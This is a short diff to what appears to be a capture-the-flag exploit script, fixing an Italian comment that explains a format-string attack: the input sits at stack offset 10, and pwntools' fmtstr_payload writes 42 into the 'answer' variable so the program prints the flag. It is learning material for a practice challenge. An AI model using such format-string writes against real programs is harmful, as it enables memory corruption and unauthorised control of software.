@@ -57,7 +57,7 @@ offset = 10
 
 
 '''
-Io scopro che il mio argomento quando uso il programma finisce nella decima posizione dello 
+Io scopro che il mio argomento quando uso il programma finisce nella decima posizione dello stack
 , voglio scrivere 42 nell'indirizzo della variabile "answer" per farmi stampare la flag (indirizzo scoperto nel debugger con "p &answer").
 '''
 payload = fmtstr_payload(offset, {answer_addr:42})
